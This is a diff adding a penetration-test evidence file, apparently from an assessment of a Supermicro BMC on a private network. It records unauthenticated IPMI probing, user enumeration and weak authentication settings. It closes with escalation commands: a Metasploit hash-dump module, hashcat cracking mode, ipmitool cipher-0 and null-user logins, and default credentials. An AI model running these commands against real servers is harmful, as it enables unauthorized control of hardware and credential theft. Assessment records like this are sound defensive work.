@@ -1,0 +1,102 @@
+============================================================
+EVIDENCE 15: IPMI ESCALATION ASSESSMENT
+Target: 10.0.0.5 (Supermicro BMC)
+Date: 2026-02-12 13:15 UTC
+============================================================
+
+--- UNIQUE HARDWARE IDENTIFIER (SYSTEM GUID) ---
+Command: IPMI Get System GUID (NetFn=0x06, Cmd=0x37)
+Authentication: NONE REQUIRED
+
+Raw IPMI Response (38 bytes):
+0600ff0700000000000000000018811c6320083700[REDACTED_GUID]70
+
+Completion Code: 0x00 (Success)
+SYSTEM GUID:     [REDACTED_GUID]
+SYSTEM UUID:     [REDACTED_GUID]
+
+GUID Breakdown:
+  Bytes 0-3: 0x33313031 = ASCII "3101" (board/serial ID)
+  Bytes 4-5: 0x4d53     = ASCII "MS" (Supermicro board code)
+  Bytes 6-11: [REDACTED_MAC] = BMC MAC address
+    OUI ac:1f:6b = Super Micro Computer, Inc. (IEEE registered)
+  Bytes 12-15: 0x00000000 = padding
+
+[CRITICAL] Factory-burned unique identifier proves single physical motherboard
+[CRITICAL] Retrieved without any authentication
+
+--- BMC IDENTIFICATION ---
+SSL Certificate: O=Super Micro Computer, OU=Software, CN=IPMI
+Web Interface: ATEN International Co Ltd. (Supermicro BMC OEM)
+IPMI Version: 2.0
+OEM IANA ID: 21317 (Supermicro)
+BMC MAC: [REDACTED_MAC]
+
+--- CHANNEL AUTHENTICATION CAPABILITIES ---
+Tested channels: 0x00, 0x01, 0x0e (ALL identical)
+
+Auth Types Enabled:
+  None:     DISABLED
+  MD2:      ENABLED [CRITICAL - cryptographically broken]
+  MD5:      ENABLED
+  Password: ENABLED
+
+User Configuration:
+  Anonymous login: ENABLED [CRITICAL]
+  Null user:       ENABLED [CRITICAL]
+  Non-null user:   DISABLED (unusual)
+
+[CRITICAL] Anonymous/null user login flags are set on ALL channels
+[CRITICAL] MD2 authentication is enabled (broken since 2004)
+
+--- RAKP USER ENUMERATION ---
+The following usernames returned RAKP Msg 2 status 0x00:
+  "admin"         -> EXISTS
+  "root"          -> EXISTS
+  "ADMIN"         -> EXISTS
+  ""  (anonymous) -> EXISTS
+  "Administrator" -> EXISTS
+
+NOTE: BMC returns truncated 17-byte RAKP responses, preventing
+hash extraction via raw sockets. Full exploitation requires
+ipmitool or Metasploit for proper IPMI 2.0 session handling.
+
+--- IPMI v1.5 COMMAND ACCESS (Auth=None) ---
+Get Channel Auth Capabilities: ALLOWED (no auth)
+Get System GUID:               ALLOWED (no auth)
+Get Device ID:                 BLOCKED (timeout)
+Get Chassis Status:            BLOCKED (timeout)
+Get User Access:               BLOCKED (timeout)
+Get LAN Configuration:         BLOCKED (timeout)
+
+The BMC allows pre-session commands without auth but requires
+authenticated sessions for operational commands.
+
+--- ESCALATION PATHS (Requires ipmitool/Metasploit) ---
+
+1. IPMI 2.0 Hash Dump (CVE-2013-4786)
+   - RAKP protocol leaks HMAC-SHA1 password hashes
+   - No authentication needed to extract hashes
+   - Crack offline with hashcat -m 7300
+   Tool: auxiliary/scanner/ipmi/ipmi_dumphashes
+
+2. Cipher 0 Authentication Bypass
+   - If cipher suite 0 is enabled, auth is bypassed entirely
+   - Grants full BMC access without any password
+   Tool: ipmitool -I lanplus -C 0 -H target -U admin -P any
+
+3. Anonymous/Null User Access
+   - Channel auth shows anonymous login enabled
+   - May grant read-only or full access without credentials
+   Tool: ipmitool -I lanplus -H target -U "" -P ""
+
+4. Default Credential Testing
+   - ADMIN/ADMIN (Supermicro default)
+   - admin/admin
+   - root/root
+   Tool: ipmitool -I lanplus -H target -U ADMIN -P ADMIN
+
+5. MD2 Authentication Downgrade
+   - Force MD2 auth (broken crypto)
+   - Intercept and crack authentication exchange
+   Tool: Custom IPMI client with MD2 support
